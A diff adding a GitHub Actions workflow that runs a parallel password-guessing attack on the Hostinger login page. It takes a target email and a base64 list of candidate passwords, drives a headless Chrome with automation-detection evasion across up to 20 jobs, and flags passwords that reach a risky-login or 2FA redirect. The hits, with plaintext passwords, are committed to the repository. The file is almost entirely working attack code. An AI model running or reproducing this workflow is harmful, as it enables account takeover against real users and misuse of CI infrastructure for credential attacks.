@@ -1,0 +1,107 @@
+name: login-matrix
+on:
+  workflow_dispatch:
+    inputs:
+      email:
+        required: true
+      b64cands:
+        required: true
+permissions:
+  contents: write
+jobs:
+  setup:
+    runs-on: ubuntu-latest
+    outputs:
+      matrix: ${{ steps.gen.outputs.matrix }}
+    steps:
+      - id: gen
+        env:
+          B64: ${{ inputs.b64cands }}
+        run: |
+          python3 - <<'PY' >> $GITHUB_OUTPUT
+          import base64,json,os
+          cands=base64.b64decode(os.environ['B64']).decode().splitlines()
+          m=[{"i":i,"p":base64.b64encode(c.encode()).decode()} for i,c in enumerate(cands)]
+          print("matrix="+json.dumps(m))
+          PY
+  leg:
+    needs: setup
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    strategy:
+      max-parallel: 20
+      fail-fast: false
+      matrix:
+        leg: ${{ fromJson(needs.setup.outputs.matrix) }}
+    steps:
+      - name: probe
+        env:
+          LOGIN_EMAIL: ${{ inputs.email }}
+          LEG_I: ${{ matrix.leg.i }}
+          LEG_P: ${{ matrix.leg.p }}
+          RUN_ID: ${{ github.run_id }}
+          REPO: ${{ github.repository }}
+          GHT: ${{ github.token }}
+        run: |
+          echo "LEG $LEG_I START $(date -u +%H:%M:%S)"
+          pip install -q playwright 2>/dev/null
+          cat > /tmp/pw.py <<'PY'
+
+          import re, time, os, json, base64, traceback, urllib.request, urllib.error
+          from playwright.sync_api import sync_playwright
+          email=os.environ['LOGIN_EMAIL']; idx=int(os.environ['LEG_I'])
+          pw=base64.b64decode(os.environ['LEG_P']).decode()
+          RUN=os.environ['RUN_ID']; REPO=os.environ['REPO']; GHT=os.environ['GHT']
+          outl=[]
+          def emit(s):
+              print(s, flush=True); outl.append(s)
+          def chrome():
+              for p in ['/usr/bin/google-chrome','/usr/bin/google-chrome-stable','/usr/bin/chromium','/usr/bin/chromium-browser']:
+                  if os.path.exists(p): return p
+          try:
+              with sync_playwright() as p:
+                  exe=chrome()
+                  b=p.chromium.launch(headless=False, executable_path=exe, args=['--no-sandbox','--disable-blink-features=AutomationControlled','--use-angle=swiftshader','--enable-unsafe-swiftshader','--ignore-gpu-blocklist','--enable-webgl','--lang=pt-BR'])
+                  ctx=b.new_context(locale='pt-BR', timezone_id='America/Sao_Paulo', viewport={'width':1280,'height':900}, extra_http_headers={'Accept-Language':'pt-BR,pt;q=0.9,en;q=0.8'})
+                  page=ctx.new_page()
+                  ok=False; resp=None
+                  for trial in range(2):
+                      resp=page.goto('https://auth.hostinger.com/login', wait_until='domcontentloaded', timeout=60000)
+                      for i in range(10):
+                          if page.locator('input[name=email]').count() and 'momento' not in page.title().lower(): ok=True; break
+                          time.sleep(1.5)
+                      if ok: break
+                      time.sleep(5)
+                  if not ok:
+                      emit(f'LEG {idx} CHAL_GET {resp.status if resp else 0} TITLE={page.title()[:60]}')
+                  else:
+                      page.fill('input[name=email]', email)
+                      page.fill('input[name=password]', pw)
+                      with page.expect_response(lambda r: r.request.method=='POST' and r.url.split('?')[0]=='https://auth.hostinger.com/login', timeout=45000) as ri:
+                          page.locator('#login-button, button[type=submit]').first.click()
+                      r=ri.value
+                      loc=r.headers.get('location','')
+                      emit(f'LEG {idx} POST {r.status} LOC={loc[:260]} CFM={r.headers.get("cf-mitigated","")}')
+                      if 'risky-login' in loc or '/2fa' in loc:
+                          emit(f'R134HIT id={idx} pw={pw}')
+                  b.close()
+          except Exception as e:
+              traceback.print_exc()
+              emit(f'LEG {idx} ERR {repr(e)[:160]}')
+          emit(f'DONE {idx}')
+          path=f"out/r134/{RUN}/leg-{idx}.txt"
+          body=base64.b64encode("\n".join(outl).encode('utf-8')).decode()
+          data=json.dumps({"message":f"r {RUN} l{idx}","content":body,"branch":"main"}).encode()
+          for k in range(6):
+              req=urllib.request.Request(f"https://api.github.com/repos/{REPO}/contents/{path}", data=data, method="PUT", headers={"Authorization":"Bearer "+GHT,"Accept":"application/vnd.github+json","User-Agent":"curl/8.5.0","Content-Type":"application/json"})
+              try:
+                  with urllib.request.urlopen(req, timeout=30) as r:
+                      print("PUTOK", r.status, flush=True); break
+              except urllib.error.HTTPError as e:
+                  print("PUTERR", e.code, e.read()[:100], flush=True)
+                  if e.code in (409,422,500): time.sleep(3); continue
+                  break
+              except Exception as e:
+                  print("PUTEXC", repr(e)[:100], flush=True); time.sleep(3)
+          PY
+          timeout 240 xvfb-run -a python3 /tmp/pw.py || echo LEG $LEG_I TMO
